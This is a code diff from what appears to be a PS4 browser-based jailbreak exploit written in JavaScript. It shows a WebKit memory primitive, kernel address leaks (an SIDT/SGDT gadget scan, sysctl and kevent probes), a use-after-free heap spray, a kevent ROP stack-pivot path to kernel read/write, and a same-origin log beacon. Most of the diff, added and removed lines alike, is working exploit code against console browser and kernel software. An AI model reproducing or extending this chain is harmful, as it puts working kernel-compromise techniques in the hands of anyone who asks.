@@ -2,11 +2,55 @@ import { establishPrimitive } from "./core.js";
 import { installWindowP, pairStatus } from "./mem.js";
 import { int64 } from "./int64.js";
 import { offsetsFor, PS4 } from "./ps4_offsets.js";
+/* Load the kevent path and afterglow at page start.  A dynamic import
+   after the WebKit primitive ran was the point where the browser hit
+   its memory limit; these modules are tiny and belong with the rest. */
+import { runHxPath } from "./hx_path.js";
+import { sidtLeak } from "./kbase_leak.js";
+import * as agModule from "./afterglow.js";
 
 const outEl = document.getElementById("out");
 const stateEl = document.getElementById("state");
 const lines = [];
 const params = new URLSearchParams(location.search);
+
+/* ---- remote log sink -------------------------------------------------
+   Every mark() line is POSTed to /log.  Run log_server.py (or
+   log-server.bat) and the full run lands in ps4-log.txt, so the console
+   screen is not the only copy. */
+const LOG_ENDPOINT = "/log";
+const LOG_SESSION = Date.now().toString(36) + "-" +
+  Math.random().toString(36).slice(2, 6);
+let logSeq = 0;
+let logSessionSent = false;
+
+function sendRaw(line) {
+  try {
+    if (typeof navigator !== "undefined" && navigator.sendBeacon) {
+      try {
+        const blob = new Blob([line + "\n"], { type: "text/plain;charset=UTF-8" });
+        if (navigator.sendBeacon(LOG_ENDPOINT, blob)) return;
+      } catch (e) {}
+    }
+    fetch(LOG_ENDPOINT, {
+      method: "POST",
+      body: line + "\n",
+      headers: { "Content-Type": "text/plain;charset=UTF-8" },
+    }).catch(function () {});
+  } catch (e) {}
+}
+
+function sendLog(tag, detail) {
+  try {
+    if (!logSessionSent) {
+      logSessionSent = true;
+      sendRaw(LOG_SESSION + " 0 SESSION " + (navigator.userAgent || ""));
+    }
+    let d = detail == null ? "" : String(detail);
+    if (d.length > 4000) d = d.slice(0, 4000) + "...";
+    sendRaw(LOG_SESSION + " " + (++logSeq) + " " + tag + (d ? " " + d : ""));
+  } catch (e) {}
+}
 
 /* The retry notice. Two things lead here: the chain throws, or it stalls
    without a word. The watchdog covers the second case. It cannot fire when
@@ -254,9 +298,7 @@ if (ramBox) {
 /* Not when the page is on its way home: log mode hides #msg, which is
    where that notice sits. */
 if (SHOW_LOG && !SENT_HOME && document.body) document.body.className = "log";
-/* `ran` says whether the kernel stage was entered. A failure before that
-   costs nothing and a reload is enough; a failure after it may leave the
-   handles armed, and then only a cold start is safe. */
+
 /* Auto-reload: when the WebKit stage fails (kernel not touched), reload
    after a short delay so public testers don't have to do it manually.
    Only the first three auto-reloads fire; after that the page stays put
@@ -277,11 +319,15 @@ function currentAutoReloads() {
   try { return parseInt(sessionStorage.getItem(AUTO_RELOAD_KEY) || "0", 10) || 0; } catch (e) { return 99; }
 }
 
+/* `ran` says whether the kernel stage was entered. A failure before that
+   costs nothing and a reload is enough; a failure after it may leave the
+   handles armed, and then only a cold start is safe. */
 function finishUI(ok, ran) {
   endWatchdog();
   hideAttempt();
   if (SHOW_LOG || !document.body) return;
   const m = document.getElementById("msg");
+  const last = lines.length ? lines[lines.length - 1] : "";
 
   if (ok) {
     resetAutoReloads();
@@ -293,7 +339,7 @@ function finishUI(ok, ran) {
   if (ran) {
     /* Kernel was touched — only a cold reboot is safe. */
     resetAutoReloads();
-    if (m) m.textContent = "Restart your console";
+    if (m) m.textContent = "Restart your console" + (last ? " — " + last : "");
     document.body.className = "fail";
     return;
   }
@@ -310,13 +356,15 @@ function finishUI(ok, ran) {
 
   /* Exhausted auto-reloads. */
   resetAutoReloads();
-  if (m) m.textContent = "Exploit failed — close browser and try again";
+  if (m) m.textContent = "Exploit failed — close browser and try again" +
+      (last ? " — " + last : "");
   document.body.className = "fail";
 }
 function mark(tag, detail) {
   lastMark = Date.now();
-  if (window._hxLog) try { window._hxLog(tag, detail); } catch(_){}
   const raw = detail;
+  if (window._hxLog) try { window._hxLog(tag, raw); } catch (e) {}
+  sendLog(tag, raw);
   detail = terse(detail);
 
   lines.push(
@@ -387,17 +435,6 @@ const SYS = {
   sysctl: 202,
   kill: 37,
   getppid: 39,
-  pipe2: 542,
-  kqueue: 362,
-  kevent: 363,
-  dynlib_get_list: 592,
-  dynlib_get_info: 593,
-  mprotect: 74,
-  dup: 41,
-  open: 5,
-  read: 3,
-  ioctl: 54,
-  fstat: 189,
 };
 const JSVALUE_UNDEFINED = new int64(0x0a, 0xfffffff7);
 const keepAlive = [];
@@ -412,6 +449,7 @@ let mainMf = null,
 
   try {
     const { key, off } = offsetsFor(navigator.userAgent);
+    mark("BUILD", "kevent-sidt-kfix-10-mprotect");
     mark("FW", key || "(not a PS4 UA)");
     if (!off) {
       try {
@@ -982,15 +1020,45 @@ let mainMf = null,
       return a.hi === 0 && a.low === 0 ? -1 : p.read4(a) | 0;
     }
 
+    /* Diagnostic: prove the KASLR defeat on its own, before afterglow
+       touches anything.  Open jb.html?afterglow=1&kbase=idt&log=1 and
+       look for HX-KBASE.  Nothing is written outside libc's unused tail
+       and that is restored. */
+    if (params.get("kbase") === "idt" || params.get("leak") === "idt") {
+      let leaked = false;
+      try {
+        const ctx = {
+          p: p, callAddr: callAddr, bufAddr: bufAddr, keepAlive: keepAlive,
+          libkernelBase: libkernelBase, webkitBase: webkitBase,
+          stubAddr: stubAddr, off: off, mark: mark, params: params,
+        };
+        const got = sidtLeak(ctx, off, mark);
+        if (got) {
+          leaked = true;
+          mark("HX-KBASE-OK", "kbase=" + got.kbase.toString(16));
+        }
+      } catch (e) {
+        mark("HX-KBASE-FAIL", e && e.message ? e.message : String(e));
+      }
+      finishUI(leaked);
+      return;
+    }
+
     if (params.get("afterglow")) {
       /* Arming requires a step from the landing page. A probe
          (afterglow=probe) fires no trigger and patches nothing, so a restored
          page may run that. */
       let agOk = false, agRan = false;
-      let ag = null;
+      /* The 14.04 UAF spray is dead (WINDOW IS EMPTY, nz=0) and four
+         attempts leave the browser close to its memory limit.  With
+         ?kevent=1 the failed spray is skipped entirely and the kevent
+         path starts with a clean heap. */
+      const KEVENT_ONLY = params.get("kevent") === "1" || params.get("afterglow") === "kevent";
+      /* `ag` must live outside the try: the kevent fallback below uses
+         the same module object (loadPayload) after afterglow returns. */
+      let ag = agModule;
       let agCtx = null;
       try {
-        ag = await import("./afterglow.js");
         // Exactly what afterglow reaches for, counted rather than guessed.
         agCtx = {
           p: p, callAddr: callAddr, bufAddr: bufAddr, errno: errno,
@@ -999,7 +1067,12 @@ let mainMf = null,
           stubAddr: stubAddr, off: off, fw: fwKey,
           prepareMany: prepareMany, runPrepared: runPrepared,
         };
-        if (params.get("afterglow") === "probe") {
+        if (KEVENT_ONLY) {
+          /* No UAF, no spray, no kernel writes.  loadPayload still needs
+             afterglow's host context. */
+          if (ag.setHost) ag.setHost(agCtx);
+          mark("HX", "kevent-only: skipping the dead afterglow UAF spray");
+        } else if (params.get("afterglow") === "probe") {
           const probed = ag.probeAfterglow(agCtx);
           agOk = !!(probed && probed.ok);
         } else {
@@ -1019,7 +1092,27 @@ let mainMf = null,
          No UAF needed — builds per-call ROP chains in shared memory,
          triggered via POPRSP stack pivot through kevent. */
       if (!agOk && fwKey === "14.04" && params.get("afterglow") !== "probe") {
-        mark("HX", "afterglow UAF failed on 14.04, trying sp_hx_krw kevent path");
+        mark("HX", "afterglow UAF failed on 14.04, trying the kevent path");
+
+        /* The old block below derived kbase by probing kread8 at guessed
+           bases, which needs the very ROP primitive it is trying to
+           build.  It is left in place, unreachable, as a record; the
+           live path is hx_path.js (sidt leak + fixed page + real ROP). */
+        try {
+          mark("HX", "hx_path was loaded at page start; entering kevent path");
+          agOk = await runHxPath(agCtx, off, params, state, mark, ag);
+        } catch (hxError) {
+          mark("HX-FAIL", hxError && hxError.message ? hxError.message : String(hxError));
+        }
+        /* A failure before stage3 touched nothing in the kernel, so a
+           page reload is enough.  Only a failure after the plant needs
+           the stronger warning. */
+        if (!agOk && !state.hxTouched) agRan = false;
+        finishUI(agOk, agRan);
+        try { history.replaceState(null, "", "index.html"); } catch (e) {}
+        return;
+
+        /* legacy, unreachable */
         try {
           const hxBridgeMod = await import("./hx_kevent.js");
           const hxKrw = await import("./sp_hx_krw.js");
@@ -1083,39 +1176,18 @@ let mainMf = null,
                   mark("HX-SYSCTL", "kern.proc.pid rc=" + sr.i32 + " pid=" + pid);
 
                   if (sr.i32 === 0) {
+                    /* Scan for kernel pointers in the kinfo_proc result.
+                       ki_paddr is typically at offset 0x180 but varies;
+                       scan the whole struct for 0xffffffff8XXXXXXX pointers */
                     const gotLen = Math.min(szDv.getUint32(0, true), 0x1000);
-                    mark("HX-SYSCTL", "kinfo_proc len=" + gotLen);
-
-                    /* Dump first 64 qwords as hex for diagnostics */
-                    var dumpLines = [];
-                    for (let dOff = 0; dOff < Math.min(gotLen, 512) && dOff <= gotLen - 8; dOff += 8) {
-                      const dHi = kpDv.getUint32(dOff + 4, true);
-                      const dLo = kpDv.getUint32(dOff, true);
-                      if (dHi !== 0 || dLo !== 0) {
-                        dumpLines.push("+" + dOff.toString(16) + "=" + dHi.toString(16) + ":" + dLo.toString(16));
-                      }
-                    }
-                    if (dumpLines.length > 0) {
-                      /* Log in chunks to avoid truncation */
-                      for (let i = 0; i < dumpLines.length; i += 8) {
-                        mark("HX-DUMP", dumpLines.slice(i, i + 8).join(" "));
-                      }
-                    } else {
-                      mark("HX-DUMP", "kinfo_proc is all zeros");
-                    }
-
-                    /* Scan for kernel pointers — canonical kernel VA on PS4:
-                       0xFFFFxxxx_YYYYYYYY where xxxx >= 8000, lo != 0.
-                       Exclude lo=0 (catches -1 sentinels like 0xFFFFFFFF:00000000)
-                       and exclude hi=0xFFFFFFFF with lo < 0x1000 (small negatives). */
                     for (let off = 0; off <= gotLen - 8; off += 8) {
                       const hi = kpDv.getUint32(off + 4, true);
                       const lo = kpDv.getUint32(off, true);
-                      if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0 &&
-                          lo !== 0 && !(hi === 0xffffffff && lo < 0x1000)) {
+                      if (hi === 0xffffffff && lo > 0x80000000 && lo < 0xf0000000) {
                         seedKva = { lo: lo, hi: hi, off: off };
                         mark("HX-SYSCTL", "kptr at +" + off.toString(16) + "=" +
                              hi.toString(16) + ":" + lo.toString(16));
+                        /* Don't break — collect the first few for diagnostics */
                         break;
                       }
                     }
@@ -1153,38 +1225,17 @@ let mainMf = null,
                   oid2Dv.setUint32(4, 15, true);  /* KERN_FILE */
 
                   const sr2 = callAddr(stubSysctl, [oid2Addr, 2, leakAddr, sz2Addr, 0, 0]);
-                  mark("HX-SYSCTL", "kern.file rc=" + sr2.i32);
                   if (sr2.i32 === 0) {
                     const gotLen = Math.min(sz2Dv.getUint32(0, true) || 0, 0x10000);
-                    mark("HX-SYSCTL", "kern.file len=" + gotLen);
-
-                    /* Dump first non-zero qwords */
-                    var kfDump = [];
-                    for (let dOff = 0; dOff < Math.min(gotLen, 256) && dOff <= gotLen - 8; dOff += 8) {
-                      const dHi = leakDv.getUint32(dOff + 4, true);
-                      const dLo = leakDv.getUint32(dOff, true);
-                      if (dHi !== 0 || dLo !== 0) {
-                        kfDump.push("+" + dOff.toString(16) + "=" + dHi.toString(16) + ":" + dLo.toString(16));
-                      }
-                    }
-                    if (kfDump.length > 0)
-                      mark("HX-DUMP", "kern.file: " + kfDump.slice(0, 16).join(" "));
-                    else
-                      mark("HX-DUMP", "kern.file is all zeros");
-
                     for (let off = 0; off <= gotLen - 8; off += 8) {
                       const hi = leakDv.getUint32(off + 4, true);
                       const lo = leakDv.getUint32(off, true);
-                      if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0 &&
-                          lo !== 0 && !(hi === 0xffffffff && lo < 0x1000)) {
+                      if (hi === 0xffffffff && lo > 0x80000000 && lo < 0xf0000000) {
                         seedKbase = new int64(lo, hi);
-                        mark("HX-SYSCTL", "kern.file kptr at +" + off.toString(16) +
-                             "=" + hi.toString(16) + ":" + lo.toString(16));
+                        mark("HX-SYSCTL", "kern.file kptr at +" + off.toString(16));
                         break;
                       }
                     }
-                  } else {
-                    mark("HX-SYSCTL", "kern.file failed (may be blocked on 14.04)");
                   }
                 }
               } else {
@@ -1195,194 +1246,12 @@ let mainMf = null,
             }
           }
 
-          /* Method C: pipe buffer kernel address leak.
-             Create a pipe, write to it, then use sysctl kern.proc.filedesc
-             (MIB {1,14,14,pid}) which on some FreeBSD versions leaks the
-             kernel vnode/pipe addresses for each fd. */
-          if (!seedKbase) {
-            try {
-              const stubSysctl = stubAddr && stubAddr.get(202);
-              const stubPipe2 = stubAddr && stubAddr.get(542);
-              const stubGetpid = stubAddr && stubAddr.get(20);
-              const stubWrite = stubAddr && stubAddr.get(4);
-              const stubClose = stubAddr && stubAddr.get(6);
-
-              mark("HX-LEAK", "Method C stubs: sysctl=" + !!stubSysctl +
-                   " pipe2=" + !!stubPipe2 + " getpid=" + !!stubGetpid +
-                   " write=" + !!stubWrite + " close=" + !!stubClose);
-              if (stubSysctl && stubPipe2 && stubGetpid) {
-                mark("HX-LEAK", "trying kern.proc.filedesc pipe leak");
-                const pid = stubGetpid ? callAddr(stubGetpid, []).i32 : 0;
-
-                /* Create a pipe to give the fd table a known object */
-                const pipeBuf = new ArrayBuffer(16);
-                const pipeDv = new DataView(pipeBuf);
-                keepAlive.push(pipeBuf, pipeDv);
-                const pipeAddr = bufAddr(pipeBuf);
-                const pipeRc = callAddr(stubPipe2, [pipeAddr, 0]);
-                const pipeRd = pipeDv.getInt32(0, true);
-                const pipeWr = pipeDv.getInt32(4, true);
-                mark("HX-LEAK", "pipe fds=" + pipeRd + "," + pipeWr + " rc=" + pipeRc.i32);
-
-                /* Write a byte so the pipe buffer gets allocated */
-                if (stubWrite && pipeWr >= 0) {
-                  const oneByte = new ArrayBuffer(4);
-                  keepAlive.push(oneByte);
-                  callAddr(stubWrite, [pipeWr, bufAddr(oneByte), 1]);
-                }
-
-                /* kern.proc.filedesc — MIB {1, 14, 14, pid}
-                   Returns filedesc info which may contain kernel addresses */
-                const fdBuf = new ArrayBuffer(0x4000);
-                const fdDv = new DataView(fdBuf);
-                keepAlive.push(fdBuf, fdDv);
-                const fdBufAddr = bufAddr(fdBuf);
-
-                const fdSzBuf = new ArrayBuffer(16);
-                const fdSzDv = new DataView(fdSzBuf);
-                keepAlive.push(fdSzBuf, fdSzDv);
-                const fdSzAddr = bufAddr(fdSzBuf);
-                fdSzDv.setUint32(0, 0x4000, true);
-                fdSzDv.setUint32(4, 0, true);
-
-                const fdOidBuf = new ArrayBuffer(32);
-                const fdOidDv = new DataView(fdOidBuf);
-                keepAlive.push(fdOidBuf, fdOidDv);
-                const fdOidAddr = bufAddr(fdOidBuf);
-                fdOidDv.setUint32(0, 1, true);    /* CTL_KERN */
-                fdOidDv.setUint32(4, 14, true);   /* KERN_PROC */
-                fdOidDv.setUint32(8, 14, true);   /* KERN_PROC_FILEDESC */
-                fdOidDv.setUint32(12, pid, true);
-
-                const fdRc = callAddr(stubSysctl, [fdOidAddr, 4, fdBufAddr, fdSzAddr, 0, 0]);
-                const fdGotLen = Math.min(fdSzDv.getUint32(0, true) || 0, 0x4000);
-                mark("HX-LEAK", "kern.proc.filedesc rc=" + fdRc.i32 + " len=" + fdGotLen);
-
-                if (fdRc.i32 === 0 && fdGotLen > 0) {
-                  /* Dump first non-zero qwords */
-                  var fdDump = [];
-                  for (let dOff = 0; dOff < Math.min(fdGotLen, 256); dOff += 8) {
-                    const dHi = fdDv.getUint32(dOff + 4, true);
-                    const dLo = fdDv.getUint32(dOff, true);
-                    if (dHi !== 0 || dLo !== 0) {
-                      fdDump.push("+" + dOff.toString(16) + "=" + dHi.toString(16) + ":" + dLo.toString(16));
-                    }
-                  }
-                  if (fdDump.length > 0)
-                    mark("HX-DUMP", "filedesc: " + fdDump.slice(0, 16).join(" "));
-
-                  /* Scan for kptrs */
-                  for (let off = 0; off <= fdGotLen - 8; off += 8) {
-                    const hi = fdDv.getUint32(off + 4, true);
-                    const lo = fdDv.getUint32(off, true);
-                    if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0 &&
-                        lo !== 0 && !(hi === 0xffffffff && lo < 0x1000)) {
-                      seedKbase = new int64(lo, hi);
-                      mark("HX-LEAK", "filedesc kptr at +" + off.toString(16) +
-                           "=" + hi.toString(16) + ":" + lo.toString(16));
-                      break;
-                    }
-                  }
-                }
-
-                /* Clean up pipe fds */
-                if (stubClose) {
-                  if (pipeRd >= 0) callAddr(stubClose, [pipeRd]);
-                  if (pipeWr >= 0) callAddr(stubClose, [pipeWr]);
-                }
-              }
-            } catch (leakErr) {
-              mark("HX-LEAK", "filedesc failed: " + (leakErr.message || leakErr));
-            }
-          }
-
-          /* Method D: dynlib_get_info (PS4 syscall 593).
-             Returns SceKernelModuleInfo which may leak module base addresses
-             that are kernel-mapped. The struct includes mapped segments. */
-          if (!seedKbase) {
-            try {
-              const stubDynlibInfo = stubAddr.get(593);
-              const stubDynlibList = stubAddr.get(592);
-              mark("HX-LEAK", "Method D stubs: dynlib_get_info=" + !!stubDynlibInfo +
-                   " dynlib_get_list=" + !!stubDynlibList);
-              if (stubDynlibInfo) {
-                mark("HX-LEAK", "trying dynlib_get_info leak");
-                /* Get list of loaded module handles */
-                const handleBuf = new ArrayBuffer(256);
-                const handleDv = new DataView(handleBuf);
-                keepAlive.push(handleBuf, handleDv);
-                const handleAddr = bufAddr(handleBuf);
-
-                const numBuf = new ArrayBuffer(8);
-                const numDv = new DataView(numBuf);
-                keepAlive.push(numBuf, numDv);
-                const numAddr = bufAddr(numBuf);
-
-                let handles = [];
-                if (stubDynlibList) {
-                  const dlRc = callAddr(stubDynlibList, [handleAddr, 64, numAddr]);
-                  const numMods = numDv.getUint32(0, true);
-                  mark("HX-LEAK", "dynlib_get_list rc=" + dlRc.i32 + " numMods=" + numMods);
-                  for (let i = 0; i < Math.min(numMods, 64); i++) {
-                    handles.push(handleDv.getInt32(i * 4, true));
-                  }
-                } else {
-                  /* Without dynlib_get_list, try common handles 0..15 */
-                  for (let i = 0; i <= 15; i++) handles.push(i);
-                }
-
-                /* Query each module for info */
-                const infoBuf = new ArrayBuffer(0x1A8);  /* sizeof(SceKernelModuleInfo) */
-                const infoDv = new DataView(infoBuf);
-                keepAlive.push(infoBuf, infoDv);
-                const infoAddr = bufAddr(infoBuf);
-
-                for (let hi = 0; hi < handles.length && !seedKbase; hi++) {
-                  /* Zero the buffer and set size field */
-                  for (let z = 0; z < 0x1A8; z += 4) infoDv.setUint32(z, 0, true);
-                  infoDv.setUint32(0, 0x1A8, true);  /* st_size */
-
-                  const diRc = callAddr(stubDynlibInfo, [handles[hi], infoAddr]);
-                  if (diRc.i32 !== 0) continue;
-
-                  /* Dump first 128 bytes for diagnostics */
-                  var diDump = [];
-                  for (let dOff = 0; dOff < 128; dOff += 8) {
-                    const dHi = infoDv.getUint32(dOff + 4, true);
-                    const dLo = infoDv.getUint32(dOff, true);
-                    if (dHi !== 0 || dLo !== 0) {
-                      diDump.push("+" + dOff.toString(16) + "=" + dHi.toString(16) + ":" + dLo.toString(16));
-                    }
-                  }
-                  if (diDump.length > 0 && hi < 4)
-                    mark("HX-DUMP", "mod[" + handles[hi] + "]: " + diDump.slice(0, 10).join(" "));
-
-                  /* Scan entire struct for kernel pointers */
-                  for (let off = 0; off <= 0x1A0; off += 8) {
-                    const qHi = infoDv.getUint32(off + 4, true);
-                    const qLo = infoDv.getUint32(off, true);
-                    if ((qHi >>> 16) === 0xffff && (qHi & 0x8000) !== 0 &&
-                        qLo !== 0 && !(qHi === 0xffffffff && qLo < 0x1000)) {
-                      seedKbase = new int64(qLo, qHi);
-                      mark("HX-LEAK", "dynlib_get_info kptr mod=" + handles[hi] +
-                           " off=+" + off.toString(16) + "=" + qHi.toString(16) + ":" + qLo.toString(16));
-                      break;
-                    }
-                  }
-                }
-                if (!seedKbase) mark("HX-LEAK", "dynlib_get_info: no kptrs found");
-              }
-            } catch (dynErr) {
-              mark("HX-LEAK", "dynlib failed: " + (dynErr.message || dynErr));
-            }
-          }
-
           /* Even without a sysctl seed, we can try the kevent path.
              armRootKq() doesn't need a kernel address — it just sets up
              the kqueue. stage3() needs one, but we might discover it
              from armRootKq's side effects on the PAGE buffer.
              Initialize the bridge with whatever we have (even null). */
-          {
+          if (seedKbase) {
             /* Init bridge — seedKbase may be null at this point */
             hxBridgeMod.initHxBridge(agCtx, seedKbase);
 
@@ -1395,14 +1264,6 @@ let mainMf = null,
             hxKrw.bindPage(hxPageBig);
 
             mark("HX", "PAGE=" + hxPageBig.toString(16));
-
-            /* Map page 0 for stage3's low-address control structures.
-               stage3 writes to addresses 16–0x808 (NULL page).
-               MAP_FIXED=0x10 | MAP_ANON=0x1000 | MAP_PRIVATE=0x2 = 0x1012
-               PROT_READ|PROT_WRITE = 3 */
-            const page0rc = callAddr(stubAddr.get(477), [0, 0x2000, 3, 0x1012, -1, 0]);
-            mark("HX", "page0 mmap lo=" + (page0rc.lo >>> 0).toString(16) +
-                 " hi=" + (page0rc.hi >>> 0).toString(16));
 
             /* Stage 1: arm the root kqueue */
             const rootKq = hxKrw.armRootKq();
@@ -1418,8 +1279,7 @@ let mainMf = null,
               for (let off = 0; off < 0x2000 - 8; off += 8) {
                 const hi = hxPageDv.getUint32(off + 4, true);
                 const lo = hxPageDv.getUint32(off, true);
-                if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0 &&
-                    lo !== 0 && !(hi === 0xffffffff && lo < 0x1000)) {
+                if (hi === 0xffffffff && lo > 0x80000000 && lo < 0xf0000000) {
                   if (scanFound < 8)
                     mark("HX-SCAN", "kptr at PAGE+" + off.toString(16) + "=" +
                          hi.toString(16) + ":" + lo.toString(16));
@@ -1431,187 +1291,10 @@ let mainMf = null,
               }
               mark("HX", "PAGE scan found " + scanFound + " kptrs");
               if (seedKbase) {
+                /* Update the bridge's kernel base now that we have one */
                 hxBridgeMod.setHxKbase(seedKbase);
                 mark("HX", "bridge kbase updated from PAGE scan");
               }
-            }
-
-            /* ===== Method E: SIDT / SGDT gadget scan =====
-               SIDT is unprivileged on AMD Jaguar (no UMIP).
-               Stores 10 bytes: 2-byte limit + 8-byte IDT base (kernel VA).
-               Scan libkernel for the prefix 0F 01 and check the ModR/M + ret.
-
-               Target patterns (little-endian u32):
-                 sidt [rdi]; ret = 0F 01 0F C3 → 0xC30F010F
-                 sgdt [rdi]; ret = 0F 01 07 C3 → 0xC307010F
-                 sidt [rsi]; ret = 0F 01 0E C3 → 0xC30E010F  (arg2)
-                 sgdt [rsi]; ret = 0F 01 06 C3 → 0xC306010F  (arg2)
-                 sidt [rax]; ret = 0F 01 08 C3 → 0xC308010F
-                 sgdt [rax]; ret = 0F 01 00 C3 → 0xC300010F
-            */
-            if (!seedKbase) {
-              mark("HX", "Method E: scanning for SIDT/SGDT gadget...");
-              const lkBase = agCtx.libkernelBase;
-              const eScanLimit = off.k_scan_stage1 || 0x40000;
-              let sidtAddr = null;
-              let sidtArgSlot = 0;  /* 0=rdi (arg1), 1=rsi (arg2) */
-
-              /* Preferred patterns in priority order */
-              const patterns = [
-                { val: 0xC30F010F, label: "sidt[rdi]", slot: 0 },
-                { val: 0xC307010F, label: "sgdt[rdi]", slot: 0 },
-                { val: 0xC30E010F, label: "sidt[rsi]", slot: 1 },
-                { val: 0xC306010F, label: "sgdt[rsi]", slot: 1 },
-              ];
-
-              /* Scan at 4-byte steps using read8 — each read gives 8 bytes,
-                 we check the low u32 (offset o) and high u32 (offset o+4).
-                 This covers all 4-byte-aligned positions in ~32K reads. */
-              for (let o = 0; o < eScanLimit - 8 && !sidtAddr; o += 4) {
-                const v = p.read8(lkBase.add32(o));
-                const lo = v.low >>> 0;
-                const hi = v.hi >>> 0;
-                for (let pi = 0; pi < patterns.length; pi++) {
-                  if (lo === patterns[pi].val) {
-                    sidtAddr = lkBase.add32(o);
-                    sidtArgSlot = patterns[pi].slot;
-                    mark("HX", patterns[pi].label + " at lk+" + o.toString(16));
-                    break;
-                  }
-                  if (hi === patterns[pi].val) {
-                    sidtAddr = lkBase.add32(o + 4);
-                    sidtArgSlot = patterns[pi].slot;
-                    mark("HX", patterns[pi].label + " at lk+" + (o + 4).toString(16));
-                    break;
-                  }
-                }
-              }
-
-              if (sidtAddr) {
-                const idtBuf = new ArrayBuffer(16);
-                const idtDv = new DataView(idtBuf);
-                keepAlive.push(idtBuf, idtDv);
-                const idtBufAddr = bufAddr(idtBuf);
-                try {
-                  /* Pass buffer addr in the right argument slot */
-                  if (sidtArgSlot === 0)
-                    callAddr(sidtAddr, [idtBufAddr]);
-                  else
-                    callAddr(sidtAddr, [0, idtBufAddr]);
-                  /* Descriptor: bytes 0-1 = limit, bytes 2-9 = base address */
-                  const baseLo = idtDv.getUint32(2, true);
-                  const baseHi = idtDv.getUint32(6, true);
-                  mark("HX", "IDT/GDT base=" + baseHi.toString(16) + ":" + baseLo.toString(16) +
-                       " limit=" + idtDv.getUint16(0, true).toString(16));
-                  if ((baseHi >>> 16) === 0xffff && (baseHi & 0x8000) !== 0) {
-                    seedKbase = new int64(baseLo, baseHi);
-                    mark("HX", "kernel seed from SIDT/SGDT!");
-                    hxBridgeMod.setHxKbase(seedKbase);
-                  } else {
-                    mark("HX", "IDT/GDT base not in kernel range");
-                  }
-                } catch (e) {
-                  mark("HX", "SIDT/SGDT call failed: " + e.message);
-                }
-              } else {
-                mark("HX", "no SIDT/SGDT gadget found in libkernel (scanned " +
-                     eScanLimit.toString(16) + " bytes)");
-              }
-            }
-
-            /* ===== Method F: kevent retrieve after armRootKq =====
-               Read back pending events — kernel might put kptrs in data/udata */
-            if (!seedKbase) {
-              mark("HX", "Method F: kevent retrieve...");
-              const evOutBuf = new ArrayBuffer(256);
-              const evOutDv = new DataView(evOutBuf);
-              keepAlive.push(evOutBuf, evOutDv);
-              const evOutAddr = bufAddr(evOutBuf);
-              /* timespec {0, 0} = poll, don't block */
-              const tsBuf = new ArrayBuffer(16);
-              const tsDv = new DataView(tsBuf);
-              keepAlive.push(tsBuf, tsDv);
-              tsDv.setUint32(0, 0, true); tsDv.setUint32(4, 0, true);
-              tsDv.setUint32(8, 0, true); tsDv.setUint32(12, 0, true);
-              const tsAddr = bufAddr(tsBuf);
-
-              const evRc = callAddr(stubAddr.get(363),
-                [rootKq, 0, 0, evOutAddr, 4, tsAddr]);
-              mark("HX", "kevent retrieve rc=" + evRc.i32);
-              if (evRc.i32 > 0) {
-                for (let ev = 0; ev < evRc.i32 && ev < 4; ev++) {
-                  const base = ev * 64;
-                  for (let off = 0; off < 32; off += 8) {
-                    const lo = evOutDv.getUint32(base + off, true);
-                    const hi = evOutDv.getUint32(base + off + 4, true);
-                    if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0 && lo !== 0) {
-                      seedKbase = new int64(lo, hi);
-                      mark("HX", "kptr from kevent retrieve ev" + ev +
-                           "+0x" + off.toString(16) + "=" +
-                           hi.toString(16) + ":" + lo.toString(16));
-                      hxBridgeMod.setHxKbase(seedKbase);
-                      break;
-                    }
-                  }
-                  if (seedKbase) break;
-                }
-              }
-              /* Dump first 64 bytes for diagnostics either way */
-              if (!seedKbase) {
-                let dump = "";
-                for (let i = 0; i < 64; i++)
-                  dump += evOutDv.getUint8(i).toString(16).padStart(2, "0");
-                mark("HX-F-DUMP", dump);
-              }
-            }
-
-            /* ===== Method G: EV_RECEIPT probe =====
-               Re-register with EV_ADD|EV_RECEIPT, kernel returns receipt
-               that may contain kernel pointers in fflags/data/udata */
-            if (!seedKbase) {
-              mark("HX", "Method G: EV_RECEIPT probe...");
-              const rcptBuf = new ArrayBuffer(64);
-              const rcptDv = new DataView(rcptBuf);
-              keepAlive.push(rcptBuf, rcptDv);
-              const rcptAddr = bufAddr(rcptBuf);
-              /* Build changelist: re-register GIDENT/0xffe9 with EV_ADD|EV_RECEIPT */
-              rcptDv.setUint32(0, 0x52544f4f, true);  /* GIDENT lo */
-              rcptDv.setUint32(4, 0x31344b50, true);   /* GIDENT hi */
-              rcptDv.setUint16(8, 0xffe9, true);       /* filter */
-              rcptDv.setUint16(10, 0x01 | 0x40, true); /* EV_ADD | EV_RECEIPT */
-
-              const rcptRc = callAddr(stubAddr.get(363),
-                [rootKq, rcptAddr, 1, rcptAddr, 1, 0]);
-              mark("HX", "EV_RECEIPT rc=" + rcptRc.i32);
-              /* Scan returned receipt for kernel pointers */
-              for (let off = 0; off < 32; off += 4) {
-                const lo = rcptDv.getUint32(off, true);
-                const hi = (off + 4 < 32) ? rcptDv.getUint32(off + 4, true) : 0;
-                if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0 && lo > 0x1000) {
-                  if (!seedKbase) {
-                    seedKbase = new int64(lo, hi);
-                    mark("HX", "kptr from EV_RECEIPT off=0x" + off.toString(16) +
-                         "=" + hi.toString(16) + ":" + lo.toString(16));
-                    hxBridgeMod.setHxKbase(seedKbase);
-                  }
-                }
-              }
-              if (!seedKbase) {
-                let dump = "";
-                for (let i = 0; i < 32; i++)
-                  dump += rcptDv.getUint8(i).toString(16).padStart(2, "0");
-                mark("HX-G-DUMP", dump);
-              }
-            }
-
-            /* ===== Method H: PAGE hex dump for diagnostics ===== */
-            if (!seedKbase) {
-              mark("HX", "Method H: PAGE hex dump (first 256 bytes)...");
-              const pageDv = new DataView(hxPageBuf);
-              let dump = "";
-              for (let i = 0; i < 256; i++)
-                dump += pageDv.getUint8(i).toString(16).padStart(2, "0");
-              mark("HX-H-DUMP", dump);
             }
 
             /* Still no seed? */
@@ -2055,6 +1738,8 @@ let mainMf = null,
             } else {
               mark("HX", "prison0 verify failed — wrong kernel base");
             }
+          } else {
+            mark("HX", "no kernel address available to seed sp_hx_krw");
           }
         } catch (hxError) {
           mark("HX-FAIL", hxError && hxError.message ? hxError.message : String(hxError));
